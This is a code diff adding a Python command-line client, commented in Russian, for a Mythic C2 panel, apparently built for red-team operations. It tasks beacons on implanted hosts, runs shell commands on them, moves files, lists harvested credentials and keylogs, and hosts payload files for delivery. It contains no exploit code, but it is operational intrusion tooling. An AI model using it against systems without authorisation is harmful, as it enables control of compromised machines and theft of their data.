+        )
+    return panel.checked(
+        "mutation($c:Int!){ updateCallback(input:{callback_display_id:$c, active:false, dead:true})"
+        " { status error } }",
+        c=args.id,
+    )
+
+
+def cmd_callback_edit(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    panel.one(callback_query("display_id"), c=args.id)
+    patch: dict[str, Any] = {"callback_display_id": args.id}
+    for name, value in (
+        ("description", args.description),
+        ("host", args.host_name),
+        ("user", args.user),
+        ("sleep_info", args.sleep),
+        ("os", args.os),
+        ("architecture", args.arch),
+    ):
+        if value is not None:
+            patch[name] = value
+    if args.lock:
+        patch["locked"] = True
+    if args.unlock:
+        patch["locked"] = False
+    if len(patch) == 1:
+        raise ToolError(
+            "не задано, что изменить: --description, --host, --user, --sleep, --os, --arch, --lock, --unlock"
+        )
+    # входной объект записывается по правилам GraphQL: имена полей без кавычек
+    literal = ", ".join(f"{key}:{json.dumps(value, ensure_ascii=False)}" for key, value in patch.items())
+    return panel.checked("mutation{ updateCallback(input:{" + literal + "}) { status error } }")
+
+
+# ---- задачи ---------------------------------------------------------------------------------
+
+
+def cmd_callback_create(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Зарегистрировать маяк вручную — например, когда нагрузка вышла на связь, а панель его не создала."""
+    given = {
+        key: value
+        for key, value in (
+            ("host", args.host),
+            ("user", args.user),
+            ("domain", args.domain),
+            ("ip", args.ip),
+            ("externalIp", args.external_ip),
+            ("processName", args.process),
+            ("sleepInfo", args.sleep),
+            ("description", args.description),
+        )
+        if value is not None
+    }
+    if args.extra:
+        given.update(json_value(args.extra, "--extra"))
+    if not given:
+        raise ToolError("задайте хотя бы --host: у маяка должны быть сведения об узле")
+    return panel.checked(
+        f"mutation($u:String!){{ createCallback(payloadUuid:$u, newCallback:{input_object(given)})"
+        " { status error } }",
+        u=args.payload,
+    )
+
+
+def create_task(
+    panel: Panel,
+    callback_id: int,
+    command: str,
+    params: Any,
+    files: list[tuple[str, str]] | None = None,
+    comment: str | None = None,
+) -> dict[str, Any]:
+    """Выдать команду маяку; files — пары (agent_file_id, имя файла)."""
+    files = files or []
+    shown = params if isinstance(params, str) else json.dumps(params)
+    # так же, как штатная библиотека Mythic: параметры объектом JSON, место выдачи — script,
+    # а файлы — списком идентификаторов и значением параметра типа File
+    answer = panel.checked(
+        "mutation($c:Int!,$cmd:String!,$params:String!,$files:[String!],$loc:String!)"
+        "{ createTask(callback_id:$c, command:$cmd, params:$params, files:$files,"
+        " tasking_location:$loc) { status error id display_id } }",
+        c=callback_id,
+        cmd=command,
+        params=shown,
+        files=[file_id for file_id, _ in files] or None,
+        loc="command_line" if isinstance(params, str) else "scripting",
+    )
+    if comment:
+        # комментарий панель принимает отдельной правкой уже созданной задачи
+        updated = panel.gql(
+            "mutation($t:Int!,$m:String!){ update_task(where:{display_id:{_eq:$t}}, _set:{comment:$m})"
+            " { affected_rows } }",
+            t=int(answer["display_id"]),
+            m=comment,
+        )["update_task"]
+        answer["comment"] = comment if updated["affected_rows"] else ""
+    return answer
+
+
+def wait_task(panel: Panel, task_id: int, timeout: float) -> dict[str, Any]:
+    deadline = time.time() + timeout
+    while True:
+        task = task_view(panel.one(task_query(), t=task_id))
+        if task["completed"] or time.time() >= deadline:
+            return task
+        time.sleep(POLL_INTERVAL)
+
+
+def finish(panel: Panel, created: dict[str, Any], args: argparse.Namespace) -> dict[str, Any]:
+    """Задача сразу или после завершения — с состоянием, выводом и файлами."""
+    task_id = int(created["display_id"])
+    if args.no_wait:
+        return {"id": task_id, "status": created["status"]}
+    return wait_task(panel, task_id, args.timeout)
+
+
+def typed_params(panel: Panel, callback_id: int, command: str, values: dict[str, str]) -> dict[str, Any]:
+    """Значения параметров в том типе, какой ждёт команда маяка (число — числом и т. п.)."""
+    parameters = {
+        item["name"]: item for item in command_parameters(panel, payload_type_of(panel, callback_id), command)
+    }
+    unknown = sorted(set(values) - set(parameters))
+    if unknown:
+        raise ToolError(
+            f"у команды «{command}» нет параметров: {', '.join(unknown)}; есть: "
+            + (
+                ", ".join(sorted(parameters))
+                or "у команды нет именованных параметров: текст передают позиционно"
+            )
+        )
+    return {
+        name: coerce(value, item["type"], name)
+        for name, item in parameters.items()
+        if (value := values.get(name)) is not None
+    }
+
+
+def payload_type_of(panel: Panel, callback_id: int) -> str:
+    return str(
+        panel.one(callback_query("display_id payload { payloadtype { name } }"), c=callback_id)["payload"][
+            "payloadtype"
+        ]["name"]
+    )
+
+
+def cmd_task_create(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    if args.arg or args.json:
+        given = dict(kv_items(args.arg, "аргумент"))
+        if args.json:
+            extra = json.loads(args.json)
+            if not isinstance(extra, dict):
+                raise ToolError("--json ждёт объект JSON")
+            given.update({key: str(value) for key, value in extra.items()})
+        params: Any = typed_params(panel, args.callback, args.command, given)
+    else:
+        params = " ".join(args.text)
+    files = [(panel.upload(path), os.path.basename(path)) for path in args.file or []]
+    created = create_task(panel, args.callback, args.command, params, files, args.comment)
+    return finish(panel, created, args)
+
+
+def cmd_task_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("c", "Int", "{callback:{display_id:{_eq:$c}}}", args.callback)
+    selection.add("s", "String", "{status:{_eq:$s}}", args.status)
+    query, variables = selection.query(
+        "task",
+        "display_id status completed command_name original_params comment timestamp"
+        " opsec_pre_blocked opsec_post_blocked callback { display_id host }",
+        args.limit,
+    )
+    return {"tasks": panel.gql(query, **variables)["task"]}
+
+
+def cmd_task_output(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    task = task_view(panel.one(task_query(), t=args.id))
+    if not args.no_wait and not task["completed"]:
+        task = wait_task(panel, args.id, args.timeout)
+    return task
+
+
+def cmd_task_artifact(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "artifacts": panel.gql(
+            "query($t:Int!){ taskartifact(where:{task:{display_id:{_eq:$t}}}, order_by:{id:asc})"
+            " { id artifact_text base_artifact host resolved needs_cleanup timestamp } }",
+            t=args.id,
+        )["taskartifact"]
+    }
+
+
+def cmd_task_reissue(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked("mutation($t:Int!){ reissue_task(task_id:$t) { status error } }", t=args.id)
+
+
+def cmd_task_opsec_bypass(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked("mutation($t:Int!){ requestOpsecBypass(task_id:$t) { status error } }", t=args.id)
+
+
+def cmd_task_comment(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    panel.affected(
+        "mutation($t:Int!,$c:String!){ update_task(where:{display_id:{_eq:$t}}, _set:{comment:$c})"
+        " { affected_rows } }",
+        t=args.id,
+        c=args.comment,
+    )
+    return {"id": args.id, "comment": args.comment}
+
+
+def command_parameters(panel: Panel, payload_type: str, command: str) -> list[dict[str, Any]]:
+    return panel.gql(
+        "query($n:String!,$c:String!){ command(where:{payloadtype:{name:{_eq:$n}}, cmd:{_eq:$c}})"
+        " { commandparameters { name cli_name type required default_value choices } } }",
+        n=payload_type,
+        c=command,
+    )["command"][0]["commandparameters"]
+
+
+def cmd_shell(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    created = create_task(panel, args.callback, "shell", args.command)
+    return finish(panel, created, args)
+
+
+def cmd_upload(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    callback = panel.one(callback_query("display_id payload { payloadtype { name } }"), c=args.callback)
+    file_id = panel.upload(args.local)
+    # параметры команды upload собираем из её описания у типа нагрузки маяка
+    params: dict[str, str] = kv_items(args.arg, "аргумент")
+    for item in command_parameters(panel, callback["payload"]["payloadtype"]["name"], "upload"):
+        if item["name"] in params:
+            continue
+        if item["type"] == "File":
+            params[item["name"]] = file_id
+        elif item["name"] in {"remote_path", "dest", "destination", "path"}:
+            params[item["name"]] = args.remote
+        elif item["required"] and not item["default_value"] and item.get("choices"):
+            params[item["name"]] = item["choices"][0]
+    if file_id not in params.values():
+        params["file_id"] = file_id
+    if args.remote not in params.values():
+        params["remote_path"] = args.remote
+    created = create_task(panel, args.callback, "upload", params, [(file_id, os.path.basename(args.local))])
+    result = finish(panel, created, args)
+    return {"local": args.local, "remote": args.remote, **result}
+
+
+def cmd_download(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    callback = panel.one(callback_query("display_id payload { payloadtype { name } }"), c=args.callback)
+    parameters = command_parameters(panel, callback["payload"]["payloadtype"]["name"], "download")
+    params: Any = {"file": args.remote} if parameters else args.remote
+    created = create_task(panel, args.callback, "download", params)
+    result = finish(panel, created, args)
+    saved = []
+    if args.output and "files" in result:
+        for item in result["files"]:
+            saved.append(save_file(panel, item, args.output))
+    return {"remote": args.remote, "saved": saved, **result}
+
+
+# ---- собранное ------------------------------------------------------------------------------
+
+
+def cmd_file_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("agent", "Boolean", "{is_download_from_agent:{_eq:$agent}}", True)
+    selection.add("c", "Int", "{task:{callback:{display_id:{_eq:$c}}}}", args.callback)
+    selection.add("m", "String", "{task:{command_name:{_eq:$m}}}", args.command)
+    query, variables = selection.query(
+        "filemeta",
+        "id agent_file_id filename_text full_remote_path_text host is_screenshot complete"
+        " deleted timestamp task { display_id command_name callback { display_id host } }",
+        args.limit,
+    )
+    return {"files": panel.gql(query, **variables)["filemeta"]}
+
+
+def cmd_file_download(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    filemeta = panel.one(
+        "query($i:Int!){ filemeta(where:{id:{_eq:$i}}) { id agent_file_id filename_text } }", i=args.id
+    )
+    return {"file": filemeta, "saved": save_file(panel, filemeta, args.output)}
+
+
+def cmd_file_upload(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "file": args.path,
+        "agent_file_id": panel.upload(args.path, delete_after_fetch=args.delete_after_fetch),
+    }
+
+
+PREVIEW_LIMIT = 40000  # знаков текста в предпросмотре файла
+
+
+def cmd_file_preview(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Содержимое файла из панели без записи на диск; бинарный файл описан размером."""
+    file_id = args.ref
+    if file_id.isdigit():
+        file_id = panel.one(
+            "query($i:Int!){ filemeta(where:{id:{_eq:$i}}) { agent_file_id } }", i=int(file_id)
+        )["agent_file_id"]
+    answer = panel.checked(
+        "mutation($f:String!){ previewFile(file_id:$f) { status error contents filename"
+        " full_remote_path host size } }",
+        f=file_id,
+    )
+    packed = "".join(str(answer.get("contents") or "").split())
+    try:
+        text = base64.b64decode(packed + "=" * (-len(packed) % 4), validate=True).decode("utf-8")
+    except (ValueError, UnicodeDecodeError):
+        text = ""
+        answer["binary"] = True
+    answer["contents"] = text[:PREVIEW_LIMIT]
+    answer["truncated"] = len(text) > PREVIEW_LIMIT
+    return answer
+
+
+def cmd_file_update(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Изменить сведения о файле в панели: комментарий, имя, пометить удалённым."""
+    changes: dict[str, Any] = {}
+    if args.comment is not None:
+        changes["comment"] = args.comment
+    if args.rename:
+        changes["filename"] = base64.b64encode(args.rename.encode()).decode()
+    if args.delete:
+        changes["deleted"] = True
+    if not changes:
+        raise ToolError("нечего менять: задайте --comment, --rename или --delete")
+    panel.affected(
+        f"mutation($i:Int!){{ update_filemeta(where:{{id:{{_eq:$i}}}}, _set:{input_object(changes)})"
+        " { affected_rows } }",
+        i=args.id,
+    )
+    return {"id": args.id, **changes}
+
+
+def cmd_artifact_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("c", "Int", "{task:{callback:{display_id:{_eq:$c}}}}", args.callback)
+    query, variables = selection.query(
+        "taskartifact",
+        "id artifact_text base_artifact host resolved needs_cleanup timestamp"
+        " task { display_id command_name callback { display_id host } }",
+        args.limit,
+    )
+    return {"artifacts": panel.gql(query, **variables)["taskartifact"]}
+
+
+def cmd_artifact_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked(
+        "mutation($a:String!,$b:String!,$h:String,$t:Int,$c:Boolean!){ createArtifact(artifact:$a,"
+        " base_artifact:$b, host:$h, task_id:$t, needs_cleanup:$c, resolved:false)"
+        " { status error id } }",
+        a=args.artifact,
+        b=args.base or args.artifact,
+        h=args.host_name,
+        t=args.task,
+        c=args.needs_cleanup,
+    )
+
+
+def cmd_artifact_resolve(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    rows = panel.affected(
+        "mutation($i:Int!){ update_taskartifact(where:{id:{_eq:$i}}, _set:{resolved:true})"
+        " { affected_rows } }",
+        i=args.id,
+    )
+    return {"id": args.id, "resolved": True, "count": rows}
+
+
+def cmd_credential_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("t", "String", "{type:{_eq:$t}}", args.type)
+    query, variables = selection.query(
+        "credential",
+        "id account realm type credential_text comment deleted timestamp metadata"
+        " task { display_id } operator { username }",
+        args.limit,
+    )
+    credentials = panel.gql(query, **variables)["credential"]
+    for item in credentials:
+        # метаданные панель хранит текстом с JSON — показываем объектом
+        try:
+            item["metadata"] = json.loads(item["metadata"]) if item["metadata"] else {}
+        except ValueError:
+            pass
+    return {"credentials": credentials}
+
+
+def cmd_credential_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked(
+        "mutation($a:String!,$c:String!,$t:String,$r:String,$m:String){ createCredential(account:$a,"
+        " credential:$c, credential_type:$t, realm:$r, comment:$m) { status error id } }",
+        a=args.account,
+        c=args.credential,
+        t=args.type,
+        r=args.realm,
+        m=args.comment,
+    )
+
+
+def cmd_credential_update(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    changes: dict[str, Any] = {}
+    for key, value in (
+        ("account", args.account),
+        ("credential_raw", args.secret),
+        ("type", args.type),
+        ("realm", args.realm),
+        ("comment", args.comment),
+    ):
+        if value is not None:
+            changes[key] = value
+    if args.metadata is not None:
+        # панель хранит метаданные учётных данных текстовой строкой с JSON
+        changes["metadata"] = json.dumps(json_value(args.metadata, "--metadata"), ensure_ascii=False)
+    if not changes:
+        raise ToolError(
+            "нечего менять: задайте --account, --secret, --type, --realm, --comment или --metadata"
+        )
+    panel.affected(
+        f"mutation($i:Int!){{ update_credential(where:{{id:{{_eq:$i}}}}, _set:{input_object(changes)})"
+        " { affected_rows } }",
+        i=args.id,
+    )
+    return {"id": args.id, **changes}
+
+
+def cmd_credential_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Пометить учётные данные удалёнными: панель убирает их из списков."""
+    rows = panel.affected(
+        "mutation($i:Int!){ update_credential(where:{id:{_eq:$i}}, _set:{deleted:true}) { affected_rows } }",
+        i=args.id,
+    )
+    return {"id": args.id, "removed": rows}
+
+
+def cmd_keylog_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("c", "Int", "{task:{callback:{display_id:{_eq:$c}}}}", args.callback)
+    query, variables = selection.query(
+        "keylog",
+        "id keystrokes_text user window timestamp task { display_id callback { display_id host } }",
+        args.limit,
+    )
+    return {"keystrokes": panel.gql(query, **variables)["keylog"]}
+
+
+def cmd_host_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    profile = panel.profile(args.profile)
+    file_id = panel.upload(args.file) if os.path.exists(args.file) else args.file
+    host = args.callback_host or panel.host
+    answer = panel.checked(
+        "mutation($i:Int!,$f:String!,$u:String!,$a:Boolean!){ c2HostFile(c2_id:$i, file_uuid:$f,"
+        " host_url:$u, remove:false, alert_on_download:$a) { status error } }",
+        i=int(profile["id"]),
+        f=file_id,
+        u=args.url,
+        a=args.alert,
+    )
+    ports = panel.profile_ports(profile["name"])
+    urls = [f"http://{host}:{port}/{args.url.lstrip('/')}" for port in ports]
+    # принимает файл любой профиль, а отдаёт — только тот, где это умеет сервер профиля:
+    # проверяем каждый адрес сами и сообщаем, отдаётся ли файл на самом деле
+    time.sleep(4)
+    served = {url: url_reachable(url) for url in urls}
+    return {
+        **answer,
+        "profile": profile["name"],
+        "agent_file_id": file_id,
+        "urls": urls,
+        "served": served,
+    }
+
+
+def url_reachable(url: str) -> bool:
+    """Отвечает ли слушатель по адресу чем-то, кроме ошибки (например, 404)."""
+    context = ssl.create_default_context()
+    context.check_hostname = False
+    context.verify_mode = ssl.CERT_NONE
+    opener = urllib.request.build_opener(urllib.request.ProxyHandler({}))
+    try:
+        request = urllib.request.Request(url, headers={"User-Agent": "Mozilla/5.0"})
+        with opener.open(request, timeout=8) as response:
+            return response.status == 200 and int(response.headers.get("Content-Length", "0") or 0) > 0
+    except urllib.error.HTTPError:
+        return False
+    except (urllib.error.URLError, OSError, TimeoutError):
+        return False
+
+
+def cmd_host_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    profile = panel.profile(args.profile)
+    return panel.checked(
+        "mutation($i:Int!,$f:String!,$u:String!){ c2HostFile(c2_id:$i, file_uuid:$f, host_url:$u,"
+        " remove:true) { status error } }",
+        i=int(profile["id"]),
+        f=args.file,
+        u=args.url,
+    )
+
+
+# ---- операция и операторы -------------------------------------------------------------------
+
+
+def optional_mutation(
+    panel: Panel, mutation: str, arguments: dict[str, tuple[str, Any]], fields: str = "status error"
+) -> dict[str, Any]:
+    """Мутация с необязательными аргументами: в запрос попадают только заданные."""
+    given = {key: (kind, value) for key, (kind, value) in arguments.items() if value is not None}
+    declared = ", ".join(f"${key}:{kind}" for key, (kind, _) in given.items())
+    passed = ", ".join(f"{key}:${key}" for key in given)
+    return panel.checked(
+        f"mutation({declared}){{ {mutation}({passed}) {{ {fields} }} }}",
+        **{key: value for key, (_, value) in given.items()},
+    )
+
+
+def input_value(value: Any) -> str:
+    """Значение поля входного объекта: вложенный словарь — тоже объект GraphQL, остальное — JSON."""
+    if isinstance(value, dict):
+        return input_object(value)
+    if isinstance(value, list):
+        return "[" + ", ".join(input_value(item) for item in value) + "]"
+    return json.dumps(value, ensure_ascii=False)
+
+
+def input_object(values: dict[str, Any]) -> str:
+    """Входной объект по правилам GraphQL: имена полей без кавычек, значения — JSON."""
+    return "{" + ", ".join(f"{key}:{input_value(value)}" for key, value in values.items()) + "}"
+
+
+OPERATION_FIELDS = (
+    "id name admin_id banner_color banner_text channel complete deleted webhook updated_at alert_count"
+)
+
+
+def my_operator(panel: Panel) -> dict[str, Any]:
+    """Учётная запись, под которой инструмент работает с панелью."""
+    return panel.one(
+        "query($u:String!){ operator(where:{username:{_eq:$u}}) { id username admin current_operation_id } }",
+        u=panel.username,
+    )
+
+
+def current_operation(panel: Panel) -> dict[str, Any]:
+    """Текущая операция: открытая у учётной записи, а если ни одна не открыта — первая в панели."""
+    chosen = my_operator(panel)["current_operation_id"]
+    if chosen is None:
+        return panel.one(f"{{ operation(order_by:{{id:asc}}, limit:1) {{ {OPERATION_FIELDS} }} }}")
+    return panel.one(
+        f"query($i:Int!){{ operation(where:{{id:{{_eq:$i}}}}) {{ {OPERATION_FIELDS} }} }}", i=chosen
+    )
+
+
+def cmd_operation_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "current": my_operator(panel)["current_operation_id"],
+        "operations": panel.gql(
+            "{ operation(order_by:{id:asc}) { id name complete deleted updated_at admin { username } } }"
+        )["operation"],
+    }
+
+
+def cmd_operation_create(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked(
+        "mutation($n:String!){ createOperation(name:$n) { status error operation_id operation_name } }",
+        n=args.name,
+    )
+
+
+def cmd_operation_use(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Открыть операцию для учётной записи: списки маяков, задач и собранного показывают её."""
+    me = my_operator(panel)
+    return panel.checked(
+        "mutation($o:Int!,$u:Int!){ updateCurrentOperation(operation_id:$o, user_id:$u)"
+        " { status error operation_id name complete } }",
+        o=args.id,
+        u=me["id"],
+    )
+
+
+def cmd_operation_webhook_test(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Отправить сообщение внешнему сервису операции (вебхуку): так проверяют его доставку."""
+    data = json.loads(args.data) if args.data else {}
+    strings = sorted(key for key, value in data.items() if not isinstance(value, str))
+    if strings:
+        raise ToolError("значения сообщения вебхука — только строки, исправьте ключи: " + ", ".join(strings))
+    return panel.checked(
+        "mutation($d:jsonb!,$t:String!){ sendExternalWebhook(webhook_data:$d, webhook_type:$t)"
+        " { status error } }",
+        d=data,
+        t=args.type or "",
+    )
+
+
+def cmd_operation_show(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    operation = current_operation(panel)
+    operation["admin"] = panel.gql(
+        "query($i:Int!){ operator(where:{id:{_eq:$i}}) { id username email active admin } }",
+        i=operation["admin_id"],
+    )["operator"]
+    operation["members"] = panel.gql(
+        "query($o:Int!){ operatoroperation(where:{operation_id:{_eq:$o}}) { id view_mode operator"
+        " { id username active admin email } } }",
+        o=operation["id"],
+    )["operatoroperation"]
+    return operation
+
+
+def cmd_operation_update(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    operation = {"id": args.id} if args.id else current_operation(panel)
+    return optional_mutation(
+        panel,
+        "updateOperation",
+        {
+            "operation_id": ("Int!", operation["id"]),
+            "name": ("String", args.name),
+            "admin_id": ("Int", args.admin),
+            "banner_color": ("String", args.banner_color),
+            "banner_text": ("String", args.banner_text),
+            "channel": ("String", args.channel),
+            "webhook": ("String", args.webhook),
+            "complete": ("Boolean", True if args.complete else None),
+            "deleted": ("Boolean", True if args.delete else None),
+        },
+    )
+
+
+def cmd_operation_log_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("w", "Boolean", "{warning:{_eq:$w}}", True if args.warnings else None)
+    selection.add("r", "Boolean", "{resolved:{_eq:$r}}", False if args.unresolved else None)
+    query, variables = selection.query(
+        "operationeventlog",
+        "id level message source warning resolved count deleted timestamp operator { username }",
+        args.limit,
+    )
+    return {"events": panel.gql(query, **variables)["operationeventlog"]}
+
+
+def cmd_operation_log_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return optional_mutation(
+        panel,
+        "createOperationEventLog",
+        {
+            "message": ("String!", args.message),
+            "level": ("String!", args.level or "info"),
+            "source": ("String!", args.source or "mythic-cli"),
+            "warning": ("Boolean!", args.warning),
+        },
+    )
+
+
+def cmd_operation_log_resolve(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    rows = panel.affected(
+        "mutation($i:Int!){ update_operationeventlog(where:{id:{_eq:$i}}, _set:{resolved:true})"
+        " { affected_rows } }",
+        i=args.id,
+    )
+    return {"id": args.id, "resolved": True, "count": rows}
+
+
+OPERATOR_FIELDS = (
+    "id username email active admin deleted account_type last_login failed_login_count current_operation_id"
+)
+
+
+def cmd_operator_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "operators": panel.gql(f"{{ operator(order_by:{{id:asc}}) {{ {OPERATOR_FIELDS} }} }}")["operator"]
+    }
+
+
+def cmd_operator_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    account: dict[str, Any] = {"username": args.name, "password": args.secret}
+    if args.email:
+        account["email"] = args.email
+    if args.bot:
+        account["bot"] = True
+    return panel.checked(f"mutation{{ createOperator(input:{input_object(account)}) {{ status error }} }}")
+
+
+def cmd_operator_status(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return optional_mutation(
+        panel,
+        "updateOperatorStatus",
+        {
+            "operator_id": ("Int!", args.id),
+            # удалённая учётная запись панель показывает и в списке активных — гасим обе
+            "active": (
+                "Boolean",
+                False if (args.inactive or args.delete) else (True if args.activate else None),
+            ),
+            "admin": ("Boolean", False if args.demote else (True if args.promote else None)),
+            "deleted": ("Boolean", True if args.delete else None),
+        },
+    )
+
+
+def cmd_operator_password(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return optional_mutation(
+        panel,
+        "updatePasswordAndEmail",
+        {
+            "user_id": ("Int!", args.id),
+            "new_password": ("String!", args.new),
+            "old_password": ("String", args.old),
+            "email": ("String", args.email),
+        },
+    )
+
+
+def cmd_operator_preferences(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    if args.set is None:
+        return panel.gql("{ getOperatorPreferences { preferences } }")["getOperatorPreferences"]
+    return panel.checked(
+        "mutation($p:jsonb!){ updateOperatorPreferences(preferences:$p) { status error } }",
+        p=json.loads(args.set),
+    )
+
+
+def cmd_operator_secrets(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    if args.set is None:
+        return panel.gql("query($i:Int!){ getOperatorSecrets(operator_id:$i) { secrets } }", i=args.id)[
+            "getOperatorSecrets"
+        ]
+    return panel.checked(
+        "mutation($i:Int!,$s:jsonb!){ updateOperatorSecrets(operator_id:$i, secrets:$s) { status error } }",
+        i=args.id,
+        s=json.loads(args.set),
+    )
+
+
+def cmd_operator_member_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "members": panel.gql(
+            "{ operatoroperation(order_by:{id:asc}) { id view_mode operator { id username active admin }"
+            " operation { id name } } }"
+        )["operatoroperation"]
+    }
+
+
+def cmd_operator_member_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    operation = current_operation(panel)
+    view_mode = {"operators": "view_mode_operators", "spectators": "view_mode_spectators"}.get(args.view, "")
+    return optional_mutation(
+        panel,
+        "updateOperatorOperation",
+        {
+            "operation_id": ("Int!", operation["id"]),
+            "add_users": ("[Int!]", [args.id]),
+            view_mode: ("[Int!]", [args.id]),
+        },
+    )
+
+
+def cmd_operator_member_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    operation = current_operation(panel)
+    return optional_mutation(
+        panel,
+        "updateOperatorOperation",
+        {"operation_id": ("Int!", operation["id"]), "remove_users": ("[Int!]", [args.id])},
+    )
+
+
+# ---- метки ----------------------------------------------------------------------------------
+
+
+def payload_type_id(panel: Panel, name: str) -> int:
+    return int(panel.one("query($n:String!){ payloadtype(where:{name:{_eq:$n}}) { id } }", n=name)["id"])
+
+
+def cmd_tagtype_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {"types": panel.gql("{ tagtype(order_by:{name:asc}) { id name color description } }")["tagtype"]}
+
+
+def cmd_tagtype_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    values: dict[str, Any] = {"name": args.name}
+    if args.color:
+        values["color"] = args.color
+    if args.description:
+        values["description"] = args.description
+    created = panel.gql(f"mutation{{ insert_tagtype_one(object:{input_object(values)}) {{ id }} }}")[
+        "insert_tagtype_one"
+    ]
+    return {"id": created["id"], **values}
+
+
+def cmd_tagtype_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked("mutation($i:Int!){ deleteTagtype(id:$i) { status error } }", i=args.id)
+
+
+def read_json(file: str | None, text: str | None, what: str) -> Any:
+    """JSON-документ из файла или из строки."""
+    if bool(file) == bool(text):
+        raise ToolError(f"для «{what}» нужен либо --file, либо --json")
+    if not file:
+        return json_value(text, what)
+    return json_value(read_text(file), what)
+
+
+def read_text(path: str) -> str:
+    if not os.path.isfile(path):
+        raise ToolError(f"файл не найден: {path}")
+    with open(path, encoding="utf-8") as source:
+        return source.read()
+
+
+def cmd_tagtype_import(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    """Типы меток из выгрузки другого экземпляра: массив JSON с полями name, color, description."""
+    types = read_json(args.file, args.json, "типы меток")
+    if not isinstance(types, list):
+        raise ToolError("файл типов меток должен быть массивом JSON")
+    return panel.checked(
+        "mutation($t:String!){ importTagtypes(tagtypes:$t) { status error } }",
+        t=json.dumps(types, ensure_ascii=False),
+    )
+
+
+def cmd_tag_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("t", "String", "{tagtype:{name:{_eq:$t}}}", args.type)
+    selection.add("c", "Int", "{callback_id:{_eq:$c}}", args.callback)
+    selection.add("k", "Int", "{task_id:{_eq:$k}}", args.task)
+    selection.add("p", "String", "{payload:{uuid:{_eq:$p}}}", args.payload)
+    query, variables = selection.query(
+        "tag",
+        "id data url source tagtype { name color } callback_id task_id payload { uuid }"
+        " credential_id filemeta_id",
+        args.limit,
+    )
+    return {"tags": panel.gql(query, **variables)["tag"]}
+
+
+def cmd_tag_add(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    type_id = (
+        int(args.type)
+        if args.type.isdigit()
+        else panel.one("query($n:String!){ tagtype(where:{name:{_eq:$n}}) { id } }", n=args.type)["id"]
+    )
+    return optional_mutation(
+        panel,
+        "createTag",
+        {
+            "tagtype_id": ("Int!", int(type_id)),
+            "callback_id": ("Int", args.callback),
+            "task_id": ("Int", args.task),
+            "payload_id": ("Int", args.payload),
+            "credential_id": ("Int", args.credential),
+            "filemeta_id": ("Int", args.file),
+            "keylog_id": ("Int", args.keylog),
+            "mythictree_id": ("Int", args.tree),
+            "response_id": ("Int", args.response),
+            "taskartifact_id": ("Int", args.artifact),
+            "url": ("String", args.url),
+            "source": ("String", args.source),
+            "data": ("jsonb!", dict(kv_items(args.data, "данные"))),
+        },
+        "status error id tag { id }",
+    )
+
+
+def cmd_tag_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    rows = panel.affected(
+        "mutation($i:Int!){ delete_tag(where:{id:{_eq:$i}}) { affected_rows } }",
+        i=args.id,
+    )
+    return {"id": args.id, "removed": rows}
+
+
+# ---- отчёты ---------------------------------------------------------------------------------
+
+
+def is_report(filemeta: dict[str, Any]) -> bool:
+    name = str(plain(filemeta.get("filename_text")))
+    return (
+        not any(filemeta.get(key) for key in ("is_payload", "is_download_from_agent", "is_screenshot"))
+        and "-report." in name
+    )
+
+
